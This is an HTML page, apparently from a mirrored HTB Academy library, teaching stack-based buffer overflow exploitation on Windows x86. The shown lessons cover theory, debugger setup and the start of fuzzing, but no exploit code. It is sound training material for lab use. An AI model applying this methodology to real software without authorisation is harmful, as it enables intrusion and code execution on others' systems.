@@ -1,0 +1,1163 @@
+<!doctype html>
+<html lang="id" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark light">
+<title>Stack-Based Buffer Overflows on Windows x86 · HTB Academy Library</title>
+<meta name="description" content="Binary exploitation is among the most essential skills for any pentester. It is usually the way to find the most advanced vulnerabilities in programs and operating systems and requires a lot of skill. Over the years,…">
+<link rel="icon" href="../../assets/img/favicon.svg" type="image/svg+xml">
+<link rel="preload" href="../../assets/fonts/inter.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="../../assets/fonts/space-grotesk.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="../../assets/css/main.css">
+<link rel="stylesheet" href="../../assets/css/components.css">
+<link rel="stylesheet" href="../../assets/css/pages.css">
+<link rel="stylesheet" href="../../assets/css/article.css">
+<link rel="stylesheet" href="../../assets/css/responsive.css">
+<script>
+try{var t=localStorage.getItem('htb-portal-theme');if(t==='light'||t==='dark')document.documentElement.dataset.theme=t}catch(e){}
+</script>
+</head>
+<body class="page-module" data-base="../../" data-page="module">
+<a class="skip-link" href="#main">Lewati ke konten</a>
+<div class="app">
+  <aside class="sidebar" id="sidebar" aria-label="Navigasi utama">
+    <div class="sidebar-inner">
+      <a class="brand" href="../../index.html" aria-label="HTB Academy Library, dashboard">
+        <span class="brand-mark"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3 5 6v5c0 4.4 2.9 8.2 7 10 4.1-1.8 7-5.6 7-10V6z"/><path d="m9 12 2 2 4-4"/></svg><span class="brand-prompt">&gt;_</span></span>
+        <span class="brand-text"><strong>HTB Academy</strong><small>Learning Library</small></span>
+      </a>
+      <nav class="nav-main"><a href="../../index.html"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg><span>Dashboard</span></a><a href="../../modules/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg><span>Modul</span></a><a href="../../paths/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="6" cy="19" r="2"/><circle cx="18" cy="5" r="2"/><path d="M8 19h5a3 3 0 0 0 3-3V8"/><path d="M6 17V9a4 4 0 0 1 4-4h2"/></svg><span>Learning Path</span></a><a href="../../bookmarks/"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg><span>Bookmark</span></a></nav>
+      <div class="side-section">
+        <div class="side-label">Kategori</div>
+        <div class="side-cats"><a class="side-cat" href="../../modules/?category=defensive"><span class="cat-dot cat-defensive"></span>Defensive</a><a class="side-cat" href="../../modules/?category=offensive"><span class="cat-dot cat-offensive"></span>Offensive</a><a class="side-cat" href="../../modules/?category=general"><span class="cat-dot cat-general"></span>General</a><a class="side-cat" href="../../modules/?category=purple"><span class="cat-dot cat-purple"></span>Purple</a></div>
+      </div>
+      <div class="side-section side-paths">
+        <div class="side-label">Learning path</div>
+        <a class="side-link" href="../../paths/">Lihat semua path <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></a>
+      </div>
+      <div class="sidebar-foot">
+        <div class="side-actions">
+          <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+          <span class="local-badge"><span class="dot"></span> Bookmark tersimpan lokal</span>
+        </div>
+      </div>
+    </div>
+  </aside>
+  <div class="app-main">
+    <header class="topbar">
+      <button class="icon-btn menu-btn" type="button" data-menu-toggle aria-label="Buka navigasi" aria-controls="sidebar" aria-expanded="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 7h16"/><path d="M4 12h16"/><path d="M4 17h16"/></svg></button>
+      <div class="topbar-title">Stack-Based Buffer Overflows on Windows x86</div>
+      <button class="search-trigger" type="button" data-search-open aria-label="Cari modul dan materi">
+        <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><span>Cari modul atau materi…</span><kbd>Ctrl K</kbd>
+      </button>
+      <div class="topbar-right">
+        <button class="icon-btn" type="button" data-theme-toggle aria-label="Ganti tema"><svg class="icon theme-moon" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M21 12.8A8.5 8.5 0 1 1 11.2 3a6.5 6.5 0 0 0 9.8 9.8z"/></svg><svg class="icon theme-sun" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.9 4.9l1.4 1.4M17.7 17.7l1.4 1.4M2 12h2M20 12h2M4.9 19.1l1.4-1.4M17.7 6.3l1.4-1.4"/></svg></button>
+      </div>
+    </header>
+    <main id="main" class="main">
+<nav class="breadcrumb"><a href="../../index.html">Dashboard</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/">Modul</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><a href="../../modules/?category=offensive">Offensive</a><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m6 9 6 6 6-6"/></svg><span>Stack-Based Buffer Overflows on Windows x86</span></nav>
+
+<header class="module-hero">
+  <div class="module-hero-main">
+    <div class="module-badges"><a class="badge cat-path" href="../../modules/?path=crest-cct-inf-preparation">CREST CCT INF Preparation</a><a class="badge cat-path" href="../../modules/?path=crest-cpsa-crt-preparation">CREST CPSA-CRT Preparation</a><a class="badge cat-path" href="../../modules/?path=intro-to-binary-exploitation">Intro to Binary Exploitation</a></div>
+    <h1>Stack-Based Buffer Overflows on Windows x86</h1>
+    <p class="module-summary">Binary exploitation is among the most essential skills for any pentester. It is usually the way to find the most advanced vulnerabilities in programs and operating systems and requires a lot of skill. Over the years,…</p>
+    <div class="module-meta">
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="m12 2 9 5-9 5-9-5z"/><path d="m3 12 9 5 9-5"/><path d="m3 17 9 5 9-5"/></svg>11 bagian</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg>±61 menit</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><path d="m21 15-5-5L5 21"/></svg>42 gambar</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M4 5.5A2.5 2.5 0 0 1 6.5 3H20v15H6.5A2.5 2.5 0 0 0 4 20.5z"/><path d="M4 20.5A2.5 2.5 0 0 1 6.5 18H20"/></svg>13.490 kata</span>
+    </div>
+    <div class="module-actions">
+      <button class="btn btn-primary" type="button" data-bookmark="stack-based-buffer-overflows-on-windows-x86" aria-pressed="false"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> <span>Bookmark</span></button>
+      <a class="btn btn-ghost" href="../../downloads/stack-based-buffer-overflows-on-windows-x86.md" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh .md</a>
+      <button class="btn btn-ghost" type="button" data-print><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 9V3h12v6"/><rect x="4" y="9" width="16" height="8" rx="2"/><path d="M6 17h12v4H6z"/></svg> Cetak</button>
+    </div>
+  </div>
+</header>
+
+<div class="reading-layout">
+  <article class="article" id="article">
+    <section class="lesson" id="section-1" data-section="1"><div class="lesson-kicker">Bagian 01</div><h1>Buffer Overflow<a class="anchor" href="#section-1" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Binary exploitation is among the most essential skills for any pentester. It is usually the way to find the most advanced vulnerabilities in programs and operating systems and requires a lot of skill. Over the years, many protections have been added to the way memory is handled by the OS Kernel and how binaries are compiled to prevent such vulnerabilities. Still, there are always newer ways to exploit minor mistakes found in binaries and utilize them to gain control over a remote machine or gain higher privilege over a local machine.</p>
+<p>As binary and memory protections become more advanced, however, so do the binary exploitation methods. This is why modern binary exploitation methods require a deep understanding of Assembly language, Computer Architecture, and the fundamentals of binary exploitation.</p>
+<p>Both Assembly language and Computer Architecture were thoroughly covered in the <a href="https://academy.hackthebox.com/course/preview/intro-to-assembly-language" target="_blank" rel="noopener noreferrer">Intro to Assembly Language</a> module, and the <a href="https://academy.hackthebox.com/course/preview/stack-based-buffer-overflows-on-linux-x86" target="_blank" rel="noopener noreferrer">Stack-Based Buffer Overflows on Linux x86</a> module also covered basics of binary exploitation on Linux.</p>
+<hr>
+<h2 id="section-1-h2-1" class="anchored">Buffer Overflows</h2>
+<p>In Binary exploitation, our primary goal is to subvert the binary's execution in a way that benefits us. Buffer Overflows are the most common type of binary exploitation, but other types of binary exploitation exist, such as <a href="https://owasp.org/www-community/attacks/Format_string_attack" target="_blank" rel="noopener noreferrer">Format String</a> exploitation and <a href="https://wiki.owasp.org/index.php/Buffer_Overflows#Heap_Overflow" target="_blank" rel="noopener noreferrer">Heap Exploitation</a>.</p>
+<p>A buffer overflow occurs when a program receives data that is longer than expected, such that it overwrites the entire buffer memory space on the <a href="https://en.wikipedia.org/wiki/Stack_(abstract_data_type)" target="_blank" rel="noopener noreferrer">stack</a>. This can overwrite the next Instruction Pointer <code>EIP</code> (<em>or <code>RIP</code> in  x86_64</em>), which causes the program to crash because it will attempt to execute instructions at an invalid memory address. By forcing the program to crash, this is the most basic example of exploiting buffer overflows - known as a Denial of Service (<code>DOS</code>) attack.</p>
+<p>Another basic attack is to overwrite a value on the stack to change the program's behavior. For example, if an exam program had a buffer overflow vulnerability, we can overwrite the buffer enough to overwrite our score. Since our exam score is stored in the stack in this example, we could take advantage of this flaw to change our score.</p>
+<p>If we are a bit more sophisticated, we can change the address of <code>EIP</code> to an instruction that will execute our shellcode. This would allow us to execute any command we want instead of just crashing the program, known as Jumping to Shellcode.</p>
+<p>With more advanced memory protections, it may not be possible to load our entire shellcode and point to it. Instead, we may use a combination of instructions from the binary to execute a particular function and overwrite various pointers to change the program execution flow. This is known as Return Oriented Programming (<code>ROP</code>) attacks.</p>
+<p>Finally, modern programs and operating systems may use the Heap instead of the Stack to store buffer memory, which would require Heap Overflows or Heap Exploitation methods.</p>
+<hr>
+<h2 id="section-1-h2-2" class="anchored">Stack Overflow</h2>
+<p>Let's start by demonstrating how the stack works in storing data. The stack has a Last-in, First-out (LIFO) design, which means we can only <code>pop</code> out the last element <code>push</code>ed into the stack. If we <code>push</code> an item into the stack, it would be located on the top of the stack. If we <code>pop</code> anything from the stack, the item located at the top of the stack would get popped.</p>
+<p>The following table demonstrates how the stack works. We can click on <code>push</code> to push a value from <code>eax</code> to the stack, and <code>pop</code> to pop the top value from the stack into <code>eax</code>:</p>
+<center>
+    <table id="stackTable" style="width:450px">
+        <tbody>
+            <tr>
+                <td style="text-align:center;vertical-align:middle;font-size:large;height:52px;width:250px">
+                </td>
+                <td style="text-align:left;vertical-align:left;background:#141d2b;border-color:#141d2b;height:52px;width:200px">
+                </td>
+            </tr>
+            <tr>
+                <td style="text-align:center;vertical-align:middle;font-size:large;height:52px;width:250px">
+                </td>
+                <td style="text-align:left;vertical-align:left;background:#141d2b;border-color:#141d2b;height:52px;width:200px">
+                </td>
+            </tr>
+            <tr>
+                <td style="text-align:center;vertical-align:middle;font-size:large;height:52px;width:250px">
+                </td>
+                <td style="text-align:left;vertical-align:left;background:#141d2b;border-color:#141d2b;height:52px;width:200px">
+                </td>
+            </tr>
+            <tr>
+                <td style="text-align:center;vertical-align:middle;font-size:large;height:52px;width:250px">
+                    0xabcdef
+                </td>
+                <td style="text-align:left;vertical-align:left;background:#141d2b;border-color:#141d2b;height:52px;width:200px">
+                    &lt;-- Top of Stack (<code>$esp</code>)
+                </td>
+            </tr>
+            <tr>
+                <td style="text-align:center;vertical-align:middle;font-size:large;height:52px;width:250px">
+                    0x12345678
+                </td>
+                <td style="text-align:left;vertical-align:left;background:#141d2b;border-color:#141d2b;height:52px;width:200px">
+                    &lt;-- Bottom of Stack (<code>$ebp</code>)
+                </td>
+            </tr>
+        </tbody>
+    </table>
+</center>
+<center>
+    <div><code>eax: </code></div>
+    <br>
+    <button id="pushStack" class="btn btn-outline-success">push</button>
+    <button id="popStack" class="btn btn-outline-success">pop</button>
+    <br><br>
+    <button id="resetStack" class="btn btn-light ml-2 module-button py-2" style="width:110px">Reset Stack</button>
+</center>
+
+<br>
+<p>The above example correctly receives buffer data, such that it never gets overflowed to the next item. Now let's review another example that does not correctly store data on the stack.</p>
+<p>The following example expects an input from us that is eight characters long. But what would happen if we sent something longer?
+Let's try to send '<code>01234567890123456789</code>':</p>
+<center>
+    <table id="stackTable2" style="width:450px">
+        <tbody>
+            <tr>
+                <td style="text-align:center;vertical-align:middle;font-size:large;height:52px;width:250px">
+                </td>
+                <td style="text-align:left;vertical-align:left;background:#141d2b;border-color:#141d2b;height:52px;width:200px">
+                </td>
+            </tr>
+            <tr>
+                <td style="text-align:center;vertical-align:middle;font-size:large;height:52px;width:250px">
+                </td>
+                <td style="text-align:left;vertical-align:left;background:#141d2b;border-color:#141d2b;height:52px;width:200px">
+                </td>
+            </tr>
+            <tr>
+                <td style="text-align:center;vertical-align:middle;font-size:large;height:52px;width:250px">
+                </td>
+                <td style="text-align:left;vertical-align:left;background:#141d2b;border-color:#141d2b;height:52px;width:200px">
+                </td>
+            </tr>
+            <tr>
+                <td style="text-align:center;vertical-align:middle;font-size:large;height:52px;width:250px">
+                    0xabcdef
+                </td>
+                <td style="text-align:left;vertical-align:left;background:#141d2b;border-color:#141d2b;height:52px;width:200px">
+                    &lt;-- Top of Stack (<code>$esp</code>)
+                </td>
+            </tr>
+            <tr>
+                <td style="text-align:center;vertical-align:middle;font-size:large;height:52px;width:250px">
+                    0x401000
+                </td>
+                <td style="text-align:left;vertical-align:left;background:#141d2b;border-color:#141d2b;height:52px;width:200px">
+                    &lt;-- Return Address (<code>$eip</code>)
+                </td>
+            </tr>
+            <tr>
+                <td style="text-align:center;vertical-align:middle;font-size:large;height:52px;width:250px">
+                    0x12345678
+                </td>
+                <td style="text-align:left;vertical-align:left;background:#141d2b;border-color:#141d2b;height:52px;width:200px">
+                    &lt;-- Bottom of Stack (<code>$ebp</code>)
+                </td>
+            </tr>
+        </tbody>
+    </table>
+</center>
+<center>
+    <div><code>eax: </code></div>
+    <br>
+    <button id="pushStack2" class="btn btn-outline-success">push</button>
+    <button id="popStack2" class="btn btn-outline-success">pop</button>
+    <br><br>
+    <button id="resetStack2" class="btn btn-light ml-2 module-button py-2" style="width:110px">Reset Stack</button>
+</center>
+
+<br>
+<p>As we can see, when we send a string that is longer than expected, it overwrites other existing values on the stack and would even overwrite the entire stack if it is long enough. Most importantly, we see that it overwrote the value at <code>EIP</code>, and when the function tries to return to this address, the program will crash since this address '<code>0x6789</code>' does not exist in memory. This happens because of the LIFO design of the stack, which grows upwards, while a long string overflows values downwards until it eventually overwrites the return address <code>EIP</code> and the bottom of the stack pointer <code>EBP</code>. This was explained in the <a href="https://academy.hackthebox.com/module/details/85" target="_blank" rel="noopener noreferrer">Intro to Assembly Language</a> module.</p>
+<p>Whenever a function is called, a new stack frame is created, and the old <code>EIP</code> address gets pushed to the top of the new stack frame, so the program knows where to return once the function is finished. For example, if our buffer input overwrites the entire stack and return address <code>EIP</code>, then the overwritten <code>EIP</code> address will be called when the function returns due to a <code>RET</code> instruction.</p>
+<p>If we calculate our input precisely, we can place a valid address in the location where <code>EIP</code> is stored. This would lead the program to go to our overwritten address when it returns and subvert the program execution flow to an address of our choosing.</p>
+<hr>
+<h2 id="section-1-h2-3" class="anchored">Real-World Examples</h2>
+<p>There have been numerous incidents where stack overflow exploits were used to break into restricted systems, like mobile phones or gaming consoles.</p>
+<p>In 2010, iPhones running on iOS 4 were jailbroken using the <a href="https://web.archive.org/web/20211001014657/https://www.theiphonewiki.com/wiki/Greenpois0n_(jailbreak)" target="_blank" rel="noopener noreferrer">greenpois0n</a> jailbreak, which utilized two different exploits to gain kernel-level access over the iPhone and install unofficial/unsigned software and apps. One of these exploits was a stack-based buffer overflow on the iPhone's <a href="https://www.theiphonewiki.com/wiki/HFS_Legacy_Volume_Name_Stack_Buffer_Overflow" target="_blank" rel="noopener noreferrer">HFS Volume Name</a>. At that time, iPhones did not automatically randomize the address space, and iOS 4.3 patched these vulnerabilities and introduced memory protections like randomizing address spaces with Address Space Layout Randomization (<a href="https://en.wikipedia.org/wiki/Address_space_layout_randomization" target="_blank" rel="noopener noreferrer">ASLR</a>).</p>
+<p>A stack-based buffer overflow exploit was also used to gain kernel-level access on the original PlayStation Portable (PSP) running Firmware v2.0. This allowed the use of pirated games as well as installing unsigned software. The <a href="https://en.wikibooks.org/wiki/PSP/Homebrew_History" target="_blank" rel="noopener noreferrer">TIFF Exploit</a> exploits a vulnerability found in the TIFF image library used in the PSP's photo viewer. This leads to code execution by simply viewing a malicious <code>.tiff</code> file in the photo viewer after setting the background to a corrupt <code>.png</code> image. Another similar stack overflow exploit was later discovered in the PSP game "Grand Theft Auto: Liberty City Stories", which had an overflow vulnerability in its Saved Game data and can be exploited by loading a malicious load file.</p>
+<p>Another example of a stack-based buffer overflow exploit was used to gain kernel-level access on the original Nintendo Wii, which also allowed the use of pirated games and the installation of unsigned software. The <a href="https://wiibrew.org/wiki/Twilight_Hack" target="_blank" rel="noopener noreferrer">Twilight Hack</a> exploits a vulnerability found in "The Legend of Zelda: Twilight Princess" game and is also exploited by loading malicious Saved Game data, by using a long name for Link's horse "Epona".</p>
+<p>Finally, in 2020 a new vulnerability was found for the PlayStation 2, almost 20 years after its initial release. The <a href="https://cturt.github.io/freedvdboot.html" target="_blank" rel="noopener noreferrer">FreeDVDBoot</a> exploits a vulnerability in the PS2's DVD player by placing a malicious "VIDEO_TS.IFO" file. This gets read by the DVD player and causes an overflow that can lead to code execution. This was the first-ever PS2 hack that is entirely software-based, as all older hacks utilized some form of hardware like a malicious memory card to load and execute unsigned software.</p>
+<p>Of course, operating systems like Windows, Linux, and macOS were always the first target for stack-based buffer overflow exploits. There have been numerous such vulnerabilities found in all of these systems and software running on them. By detecting these vulnerabilities before products go into production, we would reduce the occurrence of potentially catastrophic pitfalls.</p>
+<hr>
+<h2 id="section-1-h2-4" class="anchored">Stack Overflow Protections</h2>
+<p>As we may notice from the above examples, most of them are pretty old, aging back at least a decade. This is because modern operating systems have many protections for the stack, like preventing code execution or randomly changing the memory addresses. These protections make it so we cannot easily run our code placed on the stack or pre-calculate the memory address to jump to.</p>
+<p>However, even with these types of protections, if a program is vulnerable to a Buffer Overflow, there are advanced methods to bypass these protections. Some examples include the previously mentioned Return Oriented Programming (<code>ROP</code>) or Windows-specific exploitation methods like Egg Hunting or Structured Exception Handling (<code>SEH</code>) exploitation.</p>
+<p>Furthermore, modern compilers prevent the usage of functions that are vulnerable to Stack overflows, which significantly reduces the occurrence of stack-based buffer overflows. This is why stack-based buffer overflows are less common these days. At the same time, other more advanced types of binary exploitation are more common, as they can't be mitigated by simply enabling a protection method.</p>
+<hr>
+<h2 id="section-1-h2-5" class="anchored">Why Learn Basic Stack Overflows?</h2>
+<p>In this module, we'll learn how to gain code execution through basic stack-based buffer overflows. We will do so on applications and systems that do not have any memory protection. Otherwise, we'd require more advanced methods to gain code execution.</p>
+<p><code>But if basic stack-based overflows are no longer common these days, then why should we learn them?</code><br>
+We do so because learning them gives us a good understanding of the basics of binary exploitation and the fundamentals of exploit development.</p>
+<p>Furthermore, once we master how to detect and exploit basic stack-based buffer overflows, it will be much easier to learn <a href="https://docs.microsoft.com/en-us/cpp/cpp/structured-exception-handling-c-cpp?view=msvc-160#:~:text=Structured%20exception%20handling%20(SEH)%20is,code%20more%20portable%20and%20flexible." target="_blank" rel="noopener noreferrer">Structured Exception Handling (SEH)</a>, which is very common in modern Windows systems.</p>
+<p>Finally, once we get a good grip on basic stack overflows and basic mitigation bypasses, we would be ready to start learning advanced mitigation bypass methods, like (<code>ROP</code>) and other advanced binary exploitation methods.</p>
+</div></section>
+<section class="lesson" id="section-2" data-section="2"><div class="lesson-kicker">Bagian 02</div><h1>Debugging Windows Programs<a class="anchor" href="#section-2" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>To successfully identify and exploit buffer overflows in Windows programs, we need to debug the program to follow its execution flow and its data in memory. There are many tools we can use for debugging, like <a href="https://www.immunityinc.com/products/debugger/index.html" target="_blank" rel="noopener noreferrer">Immunity Debugger</a>, <a href="http://www.ollydbg.de" target="_blank" rel="noopener noreferrer">OllyDBG</a>, <a href="http://wingdb.com" target="_blank" rel="noopener noreferrer">WinGDB</a>, or <a href="https://www.hex-rays.com/products/ida/" target="_blank" rel="noopener noreferrer">IDA Pro</a>. However, these debuggers are either outdated (Immunity/OllyDBG) or need a pro license to use (WinGDB/IDA).</p>
+<p>In this module, we will be using <a href="https://github.com/x64dbg/x64dbg" target="_blank" rel="noopener noreferrer">x64dbg</a>, which is an excellent Windows debugger aimed specifically at binary exploitation and reverse engineering. <code>x64dbg</code> is an open-source tool developed and maintained by the community and also supports x64 debugging (unlike Immunity), so we can keep using it when we want to move to Windows x64 buffer overflows.</p>
+<p>In addition to the debugger itself, we will utilize a binary exploitation plugin to efficiently carry out many tasks required for identifying and exploiting buffer overflows. One popular plugin is <a href="https://github.com/x64dbg/mona" target="_blank" rel="noopener noreferrer">mona.py</a>, which is an excellent binary exploitation plugin, though it is no longer maintained, does not support x64, and runs on Python2 instead of Python3.<br>
+So instead, we will be using <a href="https://github.com/Andy53/ERC.Xdbg" target="_blank" rel="noopener noreferrer">ERC.Xdbg</a>, which is an open-source binary exploitation plugin for x64dbg.</p>
+<hr>
+<h2 id="section-2-h2-1" class="anchored">Installation</h2>
+<p>All of these tools are already installed on the Windows VM found at the end of the section, which you can connect to from the Pwnbox with the below command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">xfreerdp /v:&lt;target IP address&gt; /u:htb-student /p:&lt;password&gt;
+</code></pre></div><p>You can also use the same command on your own Linux VM or connect to the Windows VM with RDP on Windows or macOS. To connect to the VM from your machine, you must first connect using the VPN key found at the end of the section. It is also possible to install the tools on your own Windows VM, as shown next.</p>
+<h4>x64dbg</h4>
+<p>To install <code>x64dbg</code>, we can follow the instructions as shown in its <a href="https://github.com/x64dbg/x64dbg" target="_blank" rel="noopener noreferrer">GitHub Page</a>, and go to the <a href="https://github.com/x64dbg/x64dbg/releases/tag/snapshot" target="_blank" rel="noopener noreferrer">latest release</a> page, and download the <code>snapshot_&lt;SNIP&gt;.zip</code> file. Once we download it in our Windows VM, we can extract the <code>zip</code> archive content, rename the <code>release</code> folder to something like <code>x64dbg</code>, and move it to our <code>C:\Program Files</code> folder, or keep it in any folder we want.</p>
+<p>Finally, we can double-click on <code>C:\Program Files\x64dbg\x96dbg.exe</code> to register the shell extension and add a shortcut to our Desktop.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: <code>x64dbg</code> comes with two separate applications, one for <code>x32</code> and one for <code>x64</code>, each under their folder. Clicking on <code>x96dbg.exe</code> as noted above will register the version that matches our Windows VM, which in our case is the <code>x32</code> one.</p>
+    </div>
+</div>
+<p>Once that's done, we can find the <code>x32dbg</code> icon on our Desktop, and we can double-click it to start our debugger:
+<img class="md-image" src="../../assets/media/93/930712ac34e02d5e.webp" alt="x32dbg interface with toolbars for debugging, including CPU, log, and memory map sections." width="1600" height="864" loading="lazy" decoding="async" data-full="../../assets/media/93/930712ac34e02d5e.webp" data-caption="x32dbg interface with toolbars for debugging, including CPU, log, and memory map sections."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: To use the dark theme like the above screenshot, simply go to <code>Options &gt; Theme</code> and select <code>dark</code>.</p>
+    </div>
+</div>
+<h4>ERC</h4>
+<p>To install the <code>ERC</code> plugin, we can go to the <a href="https://github.com/Andy53/ERC.Xdbg/releases" target="_blank" rel="noopener noreferrer">release page</a>, and download the <code>zip</code> archive that matches our VM (<code>x64</code> or <code>x32</code>), which in our case is <code>ERC.Xdbg_32-&lt;SNIP&gt;.zip</code>. Once we download it to our Windows VM, we can extract its content into <code>x32dbg</code> plugins folder located in <code>C:\Program Files\x64dbg\x32\plugins</code>.</p>
+<p>When that's complete, the plugin should be ready for use. So, once we run <code>x32dbg</code>, we can type <code>ERC --help</code> in the command bar at the bottom to view <code>ERC</code>'s help menu.</p>
+<p>To view the <code>ERC</code>'s output, we must switch to the <code>Log</code> tab by clicking on it or by clicking <code>Alt+L</code>, as we can see below:
+<img class="md-image" src="../../assets/media/f4/f41cbbaaba5ec709.webp" alt="x32dbg interface showing an error requiring debugger attachment, with global argument options like ASLR and SafeSEH." width="1600" height="440" loading="lazy" decoding="async" data-full="../../assets/media/f4/f41cbbaaba5ec709.webp" data-caption="x32dbg interface showing an error requiring debugger attachment, with global argument options like ASLR and SafeSEH."></p>
+<p>We can also set a default working directory to have all output files saved to, using the following command:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell">ERC <span class="hljs-literal">--config</span> SetWorkingDirectory C:\Users\htb<span class="hljs-literal">-student</span>\Desktop\
+</code></pre></div><p>Now all of our output should be saved on our Desktop.</p>
+<hr>
+<h2 id="section-2-h2-2" class="anchored">Debugging a Program</h2>
+<p>Whenever we want to debug a program, we can either run it through <code>x32dbg</code>, or run it separately and then attach to its process through <code>x32dbg</code>.</p>
+<p>To open a program with <code>x32dbg</code>, we can select <code>File&gt;Open</code> or press <code>F3</code>, which will prompt us to select the program to be debugged. If we wanted to attach to a process/program that is already running, we could select <code>File&gt;Attach</code> or press <code>Alt+A</code>, and it will present us with various running processes accessible by our user:
+<img class="md-image" src="../../assets/media/31/317bf9c8ad29d557.webp" alt="Process list interface displaying PIDs, names, titles, and paths of running applications." width="797" height="429" loading="lazy" decoding="async" data-full="../../assets/media/31/317bf9c8ad29d557.webp" data-caption="Process list interface displaying PIDs, names, titles, and paths of running applications."></p>
+<p>We can select the process we want to debug and click on <code>Attach</code> to start debugging it.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: If we wanted to debug a process and it was not shown in the "Attach Window", we can try running x32dbg as an admin, by clicking on <code>File &gt; Restart as Admin</code>, and then we will have access to all running processes on our VM.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-2-h2-3" class="anchored">Getting Help</h2>
+<p>If we wanted any help with either of these tools, we could refer to the <a href="https://help.x64dbg.com/en/latest/" target="_blank" rel="noopener noreferrer">x64dbg documentation</a> and the <a href="https://andy53.github.io/ERC.net/api/index.html" target="_blank" rel="noopener noreferrer">ERC documentation</a>.</p>
+<p>Now that we have all of our tools set up, we can start debugging our first software to try and find a stack overflow vulnerability and exploit it.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Fuzzing Parameters<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>For stack-based buffer overflow exploitation, we usually follow five main steps to identify and exploit the buffer overflow vulnerability:</p>
+<ol>
+<li>Fuzzing Parameters</li>
+<li>Controlling EIP</li>
+<li>Identifying Bad Characters</li>
+<li>Finding a Return Instruction</li>
+<li>Jumping to Shellcode</li>
+</ol>
+<p>Usually, the first step in any binary vulnerability exercise is fuzzing various parameters and any other input the program accepts to see whether our input can cause the application to crash. If any of our input successfully causes the program to crash, we review what caused the program to crash. If we see that the program crashed because our input overwrote the <code>EIP</code> register, we likely have a stack-based buffer overflow vulnerability. All that is left is to exploit this vulnerability successfully, which can vary in difficulty depending on the OS, program architecture, and protections.</p>
+<p>Let's start by debugging a local program called <code>Free CD to MP3 Converter</code>, which can be found in the Windows VM below.</p>
+<hr>
+<h2 id="section-3-h2-1" class="anchored">Identifying Input Fields</h2>
+<p>As discussed in the previous section, we can either open our program with x32dbg or run it separately and attach to it. It is always preferable to run it separately and attach to it to ensure we would debug it exactly as it is when run normally. This may not make a lot of difference for basic programs like this one, but other programs that rely on various libraries may face some differences, which is why we prefer attaching to a process. Once our debugger is attached to <code>Free CD to MP3 Converter</code>, we can start fuzzing various input fields.</p>
